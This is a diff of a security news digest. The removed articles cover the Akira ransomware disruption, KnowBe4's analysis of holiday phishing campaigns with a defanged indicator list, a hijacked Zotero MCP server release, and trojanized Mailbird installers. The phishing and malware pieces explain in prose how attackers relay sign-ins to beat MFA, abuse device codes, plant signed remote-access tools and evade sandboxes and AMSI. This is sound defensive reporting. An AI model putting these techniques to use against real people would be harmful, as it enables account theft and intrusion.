-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, data breach)
 
 ### [Booz Allen warns widening gap between autonomous AI cyberattacks and enterprise defense readiness](https://news.google.com/rss/articles/CBMiygFBVV95cUxQbks4TktxVU54ZXQyM2daQlBtZC1KQldrZkJDY1Bhc25RZ3NnYmZ3MWVTVzU5bjFtMVFic3h6NTdaRmlxMTlFRmdBcWJLVXF1c1FzcFFLVGo1cWVkbmZuR01oNzc3WjlYVzA3S1VvU05RZTBOSWZYaUMwQ1pDM192Y0pRSzJsclRnbGswOU1LWmVBcXBqR2ZlVFlyZWxybjlMWkNTaTdxMGNVaHpzZ2RmV0ZsVU1wMkFJeHpYQU9DXzdKWnJzc1EzWktR?oc=5)
 2026-12-16 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -7302,10 +9966,6 @@ The resolved names cover WinHTTP networking, RC4 and Base64 conversion, file and
 The fixed instruction sequence of the hash loop is also the basis of the YARA rule under the Detection section.
 
 Figure 2: API-name hash routine in Ghidra (Source: Recorded Future)
-
-### [US, 12 countries disrupt Akira ransomware network](https://news.google.com/rss/articles/CBMikAFBVV95cUxNM3NpcWwxR0pZQ0M4TjZLWk1KeEFaZzA1VDYzQ3F0R0RnODNmSWtNMGdKMjBNdUZEcVV3d3ozOWRJSUdueFdRX2Z5a241T00wVVBqcGwtSllITG50UGFkNkdidFdDV3c4cUxpQkJIMzRCYXFMY0tzaXZweUtuVklfenhHQ0tYbzVmZ01EWXRuMl_SAZMBQVVfeXFMT3dqUnRVRTl5RXlNQVJMX3lXTU9EQ2llNWRYdGVQVGVhNjI2QmRySVFIWG9Ga3ZJaC1zVnpnN0Y1UUY3aGdtdm5OczlfMTdycmRWMjN2d1FuUVNVaGVHVFBOYlM2MlZqVjBIMjhvX3A5X2pNbEk1WWJYU184UDJkS0ZpaUg5c2FRNmk2TzdpdFFPbl9n?oc=5)
-2026-12-15 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
 
 ### [Kryptos Logic's Ties to Intellexa Reveals Scope of Spyware Ecosystem](https://www.darkreading.com/threat-intelligence/kryptos-logics-ties-intellexa-reveals-scope-spyware-ecosystem)
 2026-12-15 · Dark Reading
@@ -11563,436 +14223,6 @@ Evidence: press · 4 sources · full text
 
 International police seized millions of dollars in cryptocurrency and disrupted more than 300 servers and domains used by notorious ransomware gang Akira. The Russia-linked crew has targeted tens of thousands of businesses and critical infrastructure providers across Europe, North America, and Asia. The years-long effort, dubbed Operation Dystopia, culminated in a series of actions on December 9, including the arrest of one suspect in Romania who is believed to be a bulletproof hosting provider for Akira and other cybercrime groups. Law enforcement and judicial authorities also imaged more than 750 servers and sent more than 600 notifications to internet service providers about additional servers suspected of being used by Akira in violation of the providers’ terms of service. US authorities seized about $3 million in ransom payments, and beginning in November 2025, started to notify more than 1,650 victims worldwide, including more than 1,000 in America, that they were being targeted by Akira, allowing dozens of US victims to avoid the costs of encryption. The ransomware group, believed to be based in Russia, has carried out at least 1,830 confirmed attacks in the US, targeting school districts, hospitals, financial institutions, and critical infrastructure. As of December, the FBI estimates that American victims had paid roughly $400 million in ransom demands. “The Akira ransomware group profited from a widespread cyber extortion campaign that impacted victims around the world,” FBI Cyber Branch chief Brett Leatherman said in a statement on Monday. “Alongside our partners, the FBI disrupted key infrastructure used by Akira, seized over $3 million in cryptocurrency, and warned more than 1,000 potential victims, allowing dozens to avoid encryption.” Law enforcement and judicial authorities from Finland, France, Germany, Italy, Japan, the Netherlands, Poland, Romania, Sweden, Switzerland, the UK, and the US participated in Operation Dystopia, along with support from private-sector security shops Bitdefender, Intel 471, Group-IB, and Qintel. Akira has been active since March 2023. It’s one of the many splinter groups that emerged after Conti disbanded in 2022, and has remained one of the most prolific ransomware gangs ever since. The group has amassed nearly $241 million in ransomware proceeds since September 2025 and has targeted more than 12,000 victim organizations worldwide since its inception, according to Europol. ®
 
-### [Same Hooks, Faster Builds: AI Sharpens Year-End and Holiday Phishing](https://blog.knowbe4.com/ai-year-end-holiday-phishing-lures)
-2026-12-14 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> Holiday Party Invites: Same Hook, Different Endings Nobody likes feeling left out, and attackers exploit that fear of missing out with identical "you're invited" lures that...
-
-Lead Analyst names: Pulapa Tejaswini, Prabhakaran R, Jeewan Singh Jalal
-
-In the first week of December, year-end and holiday phishing reached its highest point so far: 570% above the October average. The hooks are the ones you expect: a notice that your bonus, salary, or benefits have been adjusted, you are invited to a party, or you have won a gift card. What has changed is how well they are built.
-
-One number shows how the threat actors work. 393 of the 554 sending domains that distributed explicit year-end compensation lures also sent phishing with no year-end mention in the same weeks. This shows the same threat actors keep their infrastructure running and simply rotate the subject around one seasonal hook.
-
-Across the eight campaigns we analyzed, the emails read cleanly, the sign-in pages look real, and the delivery methods differ enough that a defense tuned to one misses the next. AI lowers the cost of each step: research, writing, page building, and follow-up. The calendar gives attackers the reason, and AI gives them speed and polish.
-
-Below we cover how large the wave is, who it targets, how each lure works end to end and what your team can do before the holiday rush peaks.
-
-Key Findings
-
-The surge is steep. Starting in November, year-end and holiday themed phishing climbed up to 400%. It spiked in early November, dipped around Thanksgiving, and reached its highest point of 665% in early December.
-
-Pay is the hook. Pay, bonus, and benefits lures make up 60.8% of year-end and holiday themed phishing. Lures that tie pay to year-end notices rose about six times, while ordinary payroll and bonus emails rose only about 15%.
-
-One hook, many domains. 393 of 554 sending domains that sent explicit year-end compensation lures also sent non-year-end phishing in the same weeks.
-
-Attackers spoof the recipient. 25.3% of year-end and holiday themed emails spoofed the recipient’s own domain. Of those, 83.6% failed DMARC and 96.4% had no DKIM signature.
-
-The reach is broad. The year-end, Christmas, and Thanksgiving themed emails reached 4,144 organizations. Manufacturing received the most (13.9%), followed by finance (10.2%) and education (9.8%).
-
-Eight campaigns, four endings. The lures end in a callback scam, a live sign-in relay built to beat MFA, device code phishing or remote access software. Several carry no link to scan, and several borrow Microsoft, Google, and Bing pages along the way.
-
-The playbook overlaps. We mapped the campaigns to 18 MITRE ATT&CK techniques across nine tactics.
-
-Why Does Year-End Work So Well for Attackers?
-
-The themes repeat every year. The tradecraft behind them does not. Attackers still need believable reasons for you to act fast, and the season supplies plenty.
-
-Deadlines: Bonus cycles, compensation reviews, open enrollment, tax forms, and leave balances all hit at once. Every notice creates urgency to "review," "sign," or "confirm" something today.
-
-Celebrations: Holiday parties and team dinners fill inboxes with real invites from colleagues and event platforms, making a fake one easy to overlook.
-
-Generosity: Charity drives, giveaways, and gift cards naturally lower your guard. Few people expect a scam wrapped as a reward.
-
-Distraction and lean staffing: Out-of-office replies, skeleton crews, and rushed approvals mean fewer eyes double check odd requests, and suspicious emails take longer to report.
-
-How Big Is the Year-End Wave?
-
-KnowBe4 Threat Lab tracked year-end and holiday themed phishing through early December. Starting in November, volume climbed 446% over the October average. It jumped in the first week of November and peaked in the first half of the month above the average. After a brief Thanksgiving dip, part of a wider holiday slowdown, it climbed again and reached about 600% in early December.
-
-Figure 1: Year-end and holiday themed phishing email volume by week, October to Dec. 8, 2026.
-
-Which Lures Are Most Prevalent?
-
-Each year-end email in our dataset fell into a single lure category, and payroll is the clear favorite. Pay and benefits lures account for 30.5% of all of this phishing. Annual compensation and performance reviews add another 16.5%, and open enrollment for the 2027 plan year another 13.8%.
-
-Lure category
-
-Share of emails
-
-Pay, bonus and benefits
-
-60.8%
-
-Invites, greetings, gifts and deals
-
-26.8%
-
-HR notices and leave
-
-7.1%
-
-Finance and business
-
-5.4%
-
-Figure 2: Share of year-end and holiday themed phishing emails by lure.
-
-Year-end, Christmas, and Thanksgiving themed phishing reached 4,144 organizations. Manufacturing received the most (13.9%), ahead of finance (10.2%), education (9.8%), government (8.8%), and healthcare (8.2%). US-headquartered organizations accounted for the majority of all attacks.
-
-Figure 3: Top sectors targeted by year-end and holiday themed phishing, as a share of organizations targeted.
-
-How Is AI Changing the Year-End Playbook?
-
-AI lowers the cost of work that once took skill or time, at every stage of an attack:
-
-Research. AI can summarize public sources such as company websites, job postings and social profiles. Attackers can use that to find who handles payroll, which vendors a company uses, and which teams are traveling, then match the lure to the target.
-
-Email design. AI writes and rewrites templates, copies brand tone and layout, and produces many subject line and wording variants in minutes. Typos and awkward grammar, once a warning sign, are fading. Rotating one seasonal hook across hundreds of sending domains is cheap at this scale.
-
-Landing pages. AI coding tools can rebuild a sign-in or invitation page from a screenshot or a short description. Pages that decrypt in the browser, or one invitation template with a sign-in button for every mailbox provider, are built to be reused and changed quickly.
-
-After compromise. Personal data from gift scams feeds the next targeted campaign, and the personalization improves each time.
-
-Voice. AI-written scripts and synthetic voices make vishing attacks (callback scams) easier to run at scale.
-
-The result is the same lures with fewer mistakes and faster rebuilds. Spotting bad writing, or waiting for a known-bad domain, is no longer enough.
-
-Figure 4: The year-end and holiday theme phishing attack kill circle, from building the kit to cashing in, with the four endings and where AI helps the attacker.
-
-Year-End Pay and Bonus Lures: Same Promise, Different Tricks
-
-These campaigns all sell the same urgent hook that your pay, bonus, or benefits have changed. What varies is the delivery, with each wave engineered to bypass a specific defense.
-
-1. The Payroll Callback: No Link at All
-
-This email urges you to make sure your pay is not disrupted during the holidays by calling a listed phone number. With no links or attachments to scan, it relies entirely on a live voice call to trick the victim.
-
-Figure 5: Email template for the payroll callback campaign.
-
-2. The QR Code Hidden in an Attachment
-
-Scanning the QR code routes the victim through a Bing redirect url carrying a base64 destination, making security scanners trust the initial Microsoft link. The traffic then hits an anti-sandbox gate that requires a SHA-256 proof-of-work puzzle, deploys honeypots, fingerprints automation tools, and binds a signed token to your IP to prevent replay attacks.
-
-After clearing a spoofed security check with Turnstile and CAPTCHA that scrapes your email, you reach a real-time Adversary-in-the-Middle (AiTM) reverse proxy in front of Microsoft's login infrastructure. This proxy rewrites OAuth paths, pre-fills your email, relays Microsoft's real-time one-time code sign-in, and steals the session cookies upon code entry to log in from a server in Brazil.
-
-Figure 6: Email template for the QR code hidden in an email attachment.
-
-Figure 6a: landing page after scanning the QR code
-
-3. Microsoft Link That Ends in Device Code Phishing
-
-"End-Of-Year Compensation and Benefits Review" emails spoof the recipient's own address to send a message to itself, slipping into the inbox despite failing SPF header. You think a genuine Microsoft URL is safe? Attackers are banking on that trust, padding a legitimate Microsoft login link with extra slashes to slip past security filters.
-
-Clicking the link triggers Microsoft to handle the initial redirect. The failed silent sign-in bounces the error to the attacker's Amazon S3 reply URL. After clearing a CAPTCHA, victims reach an encrypted fake OneDrive page that decrypts in-browser to evade automated security scanners.
-
-Behind the scenes, the decrypted page polls a backend server to pull a genuine device code issued by Microsoft, auto-copies it to your clipboard, and opens Microsoft's real device login page in a pop-up under a reassuring prompt. Once you paste the code and approve the request, Microsoft hands the authentication tokens straight to the attacker's server while redirecting your screen to a decoy file.
-
-Figure 7: End-of-year compensation and benefits review email that leads to device code phishing.
-
-Figure 7a: Device code landing page.
-
-Why These Lures Work
-
-No link to scan: Whether through a phone number or a QR code, both linkless lures pull you away from your inbox's security controls before a link is ever scanned. One moves the scam onto a live voice call, while the other hides its payload as pixels in an attachment to shift you from a protected work laptop to your personal phone.
-
-Trusted pages all the way: Both the nested QR code and the device code lure borrow Microsoft's own infrastructure from start to finish, guiding you through real Bing redirects and genuine sign-in screens so nothing ever looks fake.
-
-MFA does not help: One attack relays your credentials and one-time code straight to Microsoft to steal your active session cookies, while the other tricks you into authorizing the attacker's login yourself.
-
-Holiday Party Invites: Same Hook, Different Endings
-
-Nobody likes feeling left out, and attackers exploit that fear of missing out with identical "you're invited" lures that branch into wildly different traps.
-
-4. The ADP Dinner Party: A Live Relay Built for MFA
-
-Posing as an ADP-branded "A Year to Remember" dinner invitation from HR, this lure spoofs DocuSign's notification address to slip past email gateways that automatically trust the vendor.
-
-Clicking the button redirects the victim through a Google url with their email to a new verification domain. After a Turnstile check, a replica Microsoft login screen loads directly from Microsoft servers, auto-filling your email and assets. The backend validates your password against Microsoft in real time, showing genuine error messages for typos while requesting an Authenticator code and polls until the victim approves.
-
-Figure 8: The ADP dinner party email template.
-
-Figure 8a: Landing page built for a live MFA relay.
-
-5. The Invitation That Works for Any Mailbox
-
-This lure arrives as an innocent online party invitation that asks for nothing up front, only that the recipient open the card. The link leads to a lookalike invitation page styled after brands such as Paperless Post or Greetings Island. Viewing the invitation requires signing in through Outlook, Office 365, Gmail, Yahoo Mail, AOL or another email provider, so a single template harvests credentials across multiple major platforms.
-
-Figure 9: Thanksgiving Invitation email template
-
-Figure 9a: Landing page that targets credentials across multiple major platforms.
-
-6. The Christmas Invite That Installs Remote Access
-
-Masquerading as a Punchbowl holiday card, this lure prompts to download and install a file on the PC to view the invite. The download is a validly signed ScreenConnect installer built through ConnectWise's own cloud service, so every digital signature check passes cleanly.
-
-Run it, and a brief “Preparing to install” pop-up masks a silent deployment that sets up a SYSTEM-level service configured to run even in Safe Mode. It also registers a credential provider and hooks into Windows authentication packages, which lets the attacker operate from the Windows sign-in screen with nobody logged in. Within 20 seconds, the client connects to the attacker’s relay server and hands over persistent, unattended remote control of the machine.
-
-Figure 10: The Christmas invite that installs remote access.
-
-Figure 10a: The Christmas Invite That Installs Remote Access
-
-Why These Party Invites Work
-
-Trusted ADP branding and live validation: The dinner party lure pairs familiar ADP payroll branding with a login page that queries Microsoft in real time, displaying genuine error messages if you mistype your password.
-
-A button for every mailbox: Offering sign-in options across multiple platforms lets a single template harvest credentials from any major provider while swapping invitation brands freely.
-
-Legitimate signed software: Once installed, the remote access no longer relies on your credentials, so resetting your password or MFA device will not remove the attacker.
-
-Giving-Season and Gift Scams
-
-7. The School Giveaway That Ends With "Pay for Delivery"
-
-This "Special Holiday Giveaway" baits students and staff with free luxury gifts while routing replies to an external webmail address for an advance-fee scam.
-
-Figure 11: The school giveaway email, which ends with “pay for delivery.”
-
-8. The Christmas Gift Card That Doesn't Exist
-
-This lure arrives promising a free Christmas gift card and routes you to an unbranded "Holiday Gift Card Unlock" page hosted on Netlify, where you pick a design and value between $25 and $250 for a reward that does not exist.
-
-Clicking to claim it opens an affiliate content locker that asks the victim to prove they are human by completing a partner offer, such as entering high-value sweepstakes or installing software through disguised affiliate tracking links. Following the survey path leads to prize forms that collect name, address, date of birth, phone number and email, and pass those details to third-party lead-generation services while the victim is shown ads from multiple networks. No gift card arrives. The operator earns affiliate payouts and ad impressions, and ends up with fresh personal data ready for future targeted phishing.
-
-Figure 12: The Christmas gift card email template.
-
-Figure 12a: The “Holiday Gift Card Unlock” page.
-
-Figure 12b: The affiliate content locker asking the victim to complete a partner offer.
-
-Figure 12c: The prize form that collects personal details.
-
-MITRE ATT&CK Mapping: The Same Techniques Behind Different Lures
-
-We mapped the eight campaigns above to the Mitre ATT&CK mapping. The lures look nothing alike, but the techniques behind them overlap heavily. Three patterns stand out:
-
-The sign-in is stolen, not just the password. A live relay of the Microsoft sign-in, a stolen session cookie and an approved device code all hand attackers a working session. That is why MFA did not stop them. The relay pattern appeared in the QR code and ADP dinner party campaigns, and the device code pattern in the fake OneDrive campaign.
-
-Stolen sessions turn into real access. In three campaigns, the attackers ended up signed into a cloud account. From that point they look like the employee, not like an intruder.
-
-Not every attack needs credentials. The Christmas invite installed a legitimately signed remote access tool that survives a password reset. The gift and giveaway scams skipped the sign-in and went straight for money and personal data.
-
-Defending against one lure is not enough. Defending against the technique, such as a sign-in relay or an unapproved remote access tool, covers every lure that uses it.
-
-Figure 13: MITRE ATT&CK techniques in year-end phishing campaigns, by campaign.
-
-How Can Your Users Spot These Lures?
-
-Pay changes do not arrive as QR codes. If an email claims your pay, bonus, or benefits changed, go to your HR or payroll portal directly instead of scanning a code or clicking a link.
-
-Never enter a code you did not ask for. Stop if a page asks for a device login code or an unexpected one-time passcode. Real sign-ins only ask for a code after you start the login yourself.
-
-Invitations do not need software. No party invite requires you to download and install an executable file. If one asks you to, report it right away.
-
-Clean writing is not proof. AI removes the typos and odd phrasing that once gave phishing away. Judge an email by what it asks you to do, not by how well it reads.
-
-Internal addresses can be faked. An email that appears to come from HR, a coworker, or even your own address is never proof of legitimacy.
-
-Free gifts do not come with fees or surveys. Any giveaway that demands a delivery payment, or a gift card that makes you complete partner offers first, is a scam.
-
-Report suspicious emails with your organization’s reporting tools. A single report can protect everyone else who received the attack.
-
-How KnowBe4 Can Help
-
-These campaigns start with a routine email about pay, a party, or a gift. They end with a person entering a code, signing in on a lookalike page, installing a file, or calling a number. Many carry no link to scan, borrow trusted Microsoft, Google and Bing pages, and get past MFA, so no single control is enough. KnowBe4 helps at three points:
-
-Prepare your people (KnowBe4 Security Awareness Training): Simulated phishing lets you test your users with lures like these. Training teaches that a familiar domain, a real Microsoft sign-in page and a clean, well-written email do not prove a message is safe, and the Phish Alert Button gives users a one-click way to report.
-
-Act on what users report (Remediation & Response, formerly PhishER Plus): Help your security team triage and prioritize the phishing emails users report, which matters when year-end staffing is thin. When a message is confirmed as a threat, it helps you find and remove matching messages from other mailboxes.
-
-Don’t wait for a payload to show up (Inbound Threat Detection & Response, formerly Defend): Take advantage of behavioral AI and natural language processing to analyze mail-flow patterns for the signals that give social engineering away, such as urgency, mismatched context, or a notification that doesn't fit how the sender normally behaves. It looks at language and behavior, not only file signatures or known-bad domains. That matters here, because a payroll callback with no link, a QR code in an attachment, or a link through a trusted redirect can look clean at every technical layer.
-
-Indicators of Compromise
-
-Threat Category
-
-Indicator (defanged)
-
-Fake Christmas gift card
-
-christmas-gift-card-6683c0[.]netlify[.]app/#claim
-
-Fake Christmas gift card
-
-dtvpp42hfuyb2[.]cloudfront[.]net
-
-Fake Christmas gift card
-
-lead.sparrowwingmobi[.]com
-
-Fake Christmas gift card
-
-neo.hoprly[.]com
-
-Fake Christmas gift card
-
-1wtz[.]com
-
-Fake Christmas gift card
-
-funyme[.]com/prelanders/clickbox-gta
-
-Fake Christmas gift card
-
-novalinkra[.]xyz
-
-Fake Christmas gift card
-
-datapointlane[.]site
-
-Fake invite download
-
-nba[.]conectbr[.]top/org/invitation/dload.html
-
-Fake invite download
-
-4dminfr0ntdesk[.]icu/inv/fl
-
-Fake invite download
-
-fullpaperview[.]site/christmas
-
-RMM installer
-
-lltmeetxuppp[.]us/Gi/windows_download[.]php
-
-RMM installer
-
-johnnykee[.]screenconnect[.]com/Bin/ScreenConnect[.]ClientSetup[.]exe
-
-RMM installer
-
-mytfsd[.]screenconnect[.]com/Bin/ScreenConnect[.]ClientSetup[.]exe
-
-RMM installer
-
-ccsprek12[.]screenconnect[.]com/Bin/ScreenConnect[.]ClientSetup[.]exe
-
-RMM installer
-
-mansfieldcityhall[.]screenconnect[.]com/Bin/ScreenConnect[.]ClientSetup[.]exe
-
-RMM installer
-
-puredermnola[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-jparmagnolia[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-macfarlandpainting[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-taoist[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-texascpaaa[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-daum45[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.exe
-
-RMM installer
-
-mcps[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.msi
-
-RMM installer
-
-thepeachtruck[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.msi
-
-RMM installer
-
-ticahealth[.]screenconnect[.]com/Bin/ScreenConnect.ClientSetup.msi
-
-Credential harvester
-
-ucvwfxhaht[.]matchorbitplay[.]com/village3
-
-Credential harvester
-
-gfgfg[.]fyisupport[.]com/login
-
-Credential harvester
-
-ywnjb[.]fyisupport[.]com/
-
-Credential harvester
-
-invite[.]zeravelle[.]party/
-
-Credential harvester
-
-yourreportnow[.]wixsite[.]com/employeees
-
-Credential harvester
-
-s9afmiuk[.]gotajland[.]com/
-
-Credential harvester
-
-quickverifysafeclick[.]com/Safelinnk/click67589/
-
-Credential harvester
-
-ghh[.]sherith[.]online/
-
-Credential harvester
-
-punchbowll[.]vu/enviteee/
-
-Credential harvester
-
-cloud-storage-folder-document-access-review-sign-0396[.]b-cdn[.]net
-
-Redirector
-
-workersdev-notifications[.]fyisupport[.]com/QciYfgsD
-
-Redirector
-
-roomyitsolution[.]com/3Jvc29md/m1pY/sb3VkL/Y1LmN.php
-
-Redirector
-
-shule[.]africa/mara/angel.php
-
-Redirector
-
-actoursusa[.]com/qqpiw/pqwoeiruty.php
-
-Redirector
-
-senorh[.]com[.]br/site/
-
-Redirector
-
-nba[.]conectbr[.]top/org/invitation/
-
-Redirector
-
-link-entry-o-ojvazo[.]web[.]app/
-
-Redirector
-
-team[.]vinhonotrem[.]com[.]br/[.]com/
-
-Device code page
-
-v1[.]quikrq[.]com/static-export/api/visitor/country
-
-Device code page
-
-cloud[.]palencia-constructionllc[.]com/common/login
-
-About KnowBe4 Threat Lab
-
-KnowBe4 Threat Lab is a research and analysis endeavor by seasoned cybersecurity professionals that discovers and investigates the latest phishing techniques and develops strategies to preemptively combat these threats. KnowBe4 Threat Lab specializes in researching and mitigating email threats and phishing attacks, using a combination of expert analysis and crowdsourced intelligence.
-
 ### [Strengthening Threat-Informed Defense with MITRE ATT&CK and ATLAS](https://feeds.fortinet.com/~/976803398/0/fortinet/blogs~Strengthening-ThreatInformed-Defense-with-MITRE-ATTCK-and-ATLAS)
 2026-12-14 · Fortinet Blog · Fortinet
 Evidence: first-party · single source · full text
@@ -13073,56 +15303,6 @@ Another is not-for-profit Catholic private health service Cabrini Health, which 
 
 While core patient records had not been accessed, some information related to the administrative management of patient health information was affected, the provider said.
 
-### [Zotero MCP Server Release Hijacked to Deliver Malware for Windows and macOS](https://thehackernews.com/2026/12/official-zotero-mcp-server-release.html)
-2026-12-14 · The Hacker News
-Evidence: press · single source · full text
-
-> Threat actors compromised "zotero-mcp-server," a Python package used for connecting artificial intelligence (AI) assistants to Zotero, to deliver a malware loader targeting...
-
-Threat actors compromised "zotero-mcp-server," a Python package used for connecting artificial intelligence (AI) assistants to Zotero, to deliver a malware loader targeting Windows and macOS systems.
-
-"Zotero-mcp-server" is a Python package that allows AI assistants to directly interact with Zotero, a reference management application designed for collecting, organizing, and citing research sources and bibliographic references.
-
-The Model Context Protocol (MCP server has more than 10,000 weekly downloads on the Python Package Index (PyPI) repository and more than 6,400 stars on GitHub.
-
-The software supply chain attack, which occurred on December 10, 2026, involved the attackers leveraging the project's legitimate GitHub release infrastructure to distribute version 0.18.1 containing a hidden malware downloader designed to infect Windows and macOS machines.
-
-The threat actor has been observed using the project maintainer's stolen credentials to push version 0.18.1 without their knowledge. As of writing, the malicious version has been quarantined on PyPI. The latest safe version listed on PyPI and the official MCP Registry is 0.18.0.
-
-"The project's release workflow also tried to publish 0.18.2 to PyPI, but PyPI rejected the upload at 21:23 UTC (403 The given token isn't allowed to upload to project 'zotero-mcp-server'), so 0.18.2 is not on PyPI," StepSecurity said.
-
-It's worth noting that installing the package does not automatically run the dropper. It's triggered only when a legitimate zotero-mcp subcommand is executed by an MCP client, such as "zotero-mcp serve" or "zotero-mcp version."
-
-"When an eligible user starts the MCP server or runs certain other valid CLI subcommands, the downloader fetches and launches native malware on Windows or macOS," Socket researcher Joseph Edwards said.
-
-The attack chain also skips the payload while the project's own tests run, and only runs on machines where a user has set the tool up, thereby allowing it to evade most automated sandboxes.
-
-According to SafeDep's Kunal Singh, the macOS version of the dropper delivers a ZIP archive ("rich-cf-2-mac.zip"), from which it unpacks and installs MyApp.app ("com.sdk.MyApp"), a universal Mach-O binary capable of fetching an AppleScript from "adoptionsanjose[.]com" and running it with osascript.
-
-In other words, the threat actor who controls the domain can run arbitrary AppleScript on any Mac that starts this MCP server. The dropper also removes the "com.apple.quarantine" attribute from the ZIP archive to sidestep macOS Gatekeeper protections.
-
-On Windows hosts, the dropper runs an intermediate binary ("rich-cf-2.exe") responsible for decoding a payload concealed within a fake TrueType font; disables Windows Antimalware Scan Interface (AMSI), and Event Tracing for Windows (ETW), and Windows Lockdown Policy (WLDP); and checks for sandboxed environments, before unleashing the payload.
-
-The malware, for its part, fingerprints the infected machine, including collecting its firmware (SMBIOS), PCI devices, display, screen size, disk serial, memory, installed software, keyboard layouts, user name, and computer name, Socket said.
-
-It also executes a native portable executable (with the debug path "praisolcroaglarix.pdb") with clipboard substitution, browser-file collection, screenshot capture, and configuration-driven download capabilities.
-
-The project's Docker images on GitHub Container Registry (GHCR) have also been compromised with the same downloader in the following tags -
-
-latest
-
-main
-
-0.18
-
-0.18.1
-
-"The images run on Linux (amd64 and arm64), and _stage_once() has only macOS and Windows branches," Singh said. "The dropper does not run inside these containers. The images still contain working macOS and Windows malware in /app/assets/."
-
-It's unclear how the attacker obtained the ability to push commits and tags as the maintainer. It's also not known what the AppleScript code served by the server is, or what the final implant does.
-
-Users who have downloaded the affected MCP server are advised to revert to a safe version, block known network indicators, and rotate every possible secret the machine could reach from a clean device.
-
 ### [UK nuclear fusion agency pulls plug on Microsoft services after cyberattack](https://www.theregister.com/cyber-crime/2026/12/14/uk-nuclear-fusion-agency-pulls-plug-on-microsoft-services-after-cyberattack/5316366)
 2026-12-14 · The Register Security
 Evidence: press · 2 sources · full text
@@ -13223,63 +15403,9 @@ Disclaimer: The data and content written in this blog is based on on open web in
 
 The post Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness appeared first on Cyble.
 
-### [Deloitte Suffers Cyberattack, Confirms Unauthorised Access to Employee Payroll Records](https://news.google.com/rss/articles/CBMivgFBVV95cUxNRGJTMGppblpnYm8zRzE3cDBNRGw4V3BQX0pJV01zVkEtcU14TldQd3B4ZUFPNzhsMmJ5d05TSW9rVU1pZkNKS0ljYTlibEhjakJ6V3Q1UEM4RVZDS2hPN2FndjlqUDNVX25RZWVuM3U0ME5WaDlqOG93ZGJJVFZUM2hCRXhfVVhwRV9JS3hmS1JlSm8xa2d5R01rNUQxQXJEUzFaa25XZmRyTF9DazRMNHF5M2xkWG5FLVZZNUpB?oc=5)
+### [Deloitte discloses data breach affecting employee payroll info](https://news.google.com/rss/articles/CBMirwFBVV95cUxOYkNaeklmbXRyemVCSTJ0VHJIZ0NGLWZmcUs5LUxBeWJCRThNREUwVGl5bXpvTkF2S1JJdEtuRGxPemNDcER5R2dQWGdQdlVJRTR3UXJBb09VUjVWWF9EbXVZMjBQcHB3Z2t2OWVrRnhoRTNRWVVnY2lkN3dWcEZaSVBFbHpkeFdLOWFpOUtQcmpidkdwSEFLR2VEb2NJVTBaZTIxcHdoSkl1QXVGcUFr0gG0AUFVX3lxTE1SSV9sVzhUdWpHUkVJQmgxSm1DVFYyWUlOcklYcWxMX1hzbEFENGxuQWlWOV9wT01xUk5rOUdIdWwzS2FmYi1Ob0lIRUNUOHVIMFd3MENhU3I2Z3k0V0d6NFFnMXN1X1RFMHp0MWFGdkhCRWVRdTlfdlUtYk1ZdVhvcWotYW5IcVNZNHNxamNob2hLTHdOLWJfb1BYZHpQWDVoaURmYUI2WTk0azF3b1Z0MTdZTw?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Malware Found in Official Mailbird Email Client Installers and In-App Updates for Windows](https://thehackernews.com/2026/12/malware-found-in-official-mailbird.html)
-2026-12-14 · The Hacker News
-Evidence: press · 2 sources · full text
-
-> The malware gave a potential attacker a way into an affected computer, and the company cannot confirm whether anyone used it
-
-Some official Windows installers and in-app updates for Mailbird Next, the rebuilt version of the Mailbird email client, were modified to include malware, the company said over the weekend.
-
-The malware gave a potential attacker a way into an affected computer, and the company cannot confirm whether anyone used it. Genuine and tampered packages carried the same version number, 4.38.2, so having that version does not by itself mean a computer was infected.
-
-Updating to version 4.39.1 or later is how a user finds out whether malware is on their computer: the update detects the malware, shows a security alert in the app, and removes it. No alert after the update means that the specific malware was not found on the computer.
-
-The tampered packages were 64-bit Windows builds of version 4.38.2, which was released on November 19. A limited number of users were affected, none on Mac or mobile, and everyone potentially affected has been informed, the company says, without giving a count.
-
-It does not say when the tampering began or when it was found, and it does not mention the older Mailbird client.
-
-Version 4.39.1 came out over the weekend and is listed in the release notes as an important security update. The details here come from Mailbird's security notice, published under the name of its chief executive, Michael Bodekaer.
-
-Mailbird Next launched on October 5 as a single email app for Windows and Mac, rebuilt from the ground up, and the older client continues to work alongside it, the launch announcement said.
-
-The company reverse-engineered the malware and ran it on isolated systems to observe its behavior. "It was a broad access malware and not specifically targeting Mailbird email/data," the notice says.
-
-"We cannot confirm whether that potential access was used on any individual computer," it adds. An alert from the update does not by itself mean that information was accessed.
-
-The company removed the affected downloads from the web addresses where they were offered and informed Cloudflare and the DNS providers involved so they could block access to the malware. It investigated the root cause and has added security measures, but the notice does not say how the tampering got into its downloads and updates.
-
-What Users Should Do
-
-For anyone who has installed or updated Mailbird Next on Windows, the notice outlines these steps.
-
-Update to version 4.39.1 or later and watch for the security alert in the app. The update removes the identified malware where it finds it.
-
-Update the antivirus software and its threat definitions, then run a full scan. Do not turn protection off or bypass Windows security warnings. A clean scan does not guarantee that the computer is free of malware.
-
-If the update found malware, change the passwords for email and other sensitive accounts on the computer from a different trusted device. Revoke active sessions and app passwords where possible, review account activity and connected applications, and turn on multifactor authentication.
-
-If the computer was affected, reinstall Windows using trusted installation media, even after the malware has been removed. Arrange backups and recovery with an IT or security team, and keep the security alerts and logs before cleaning up.
-
-The update targets only the malware the company has identified, the notice says. Targeted removal cannot rule out other changes to an affected computer, and a computer with no alert could still have had its information accessed. Users should not reinstall 4.38.2 or reuse an old installer.
-
-What to Block and Check
-
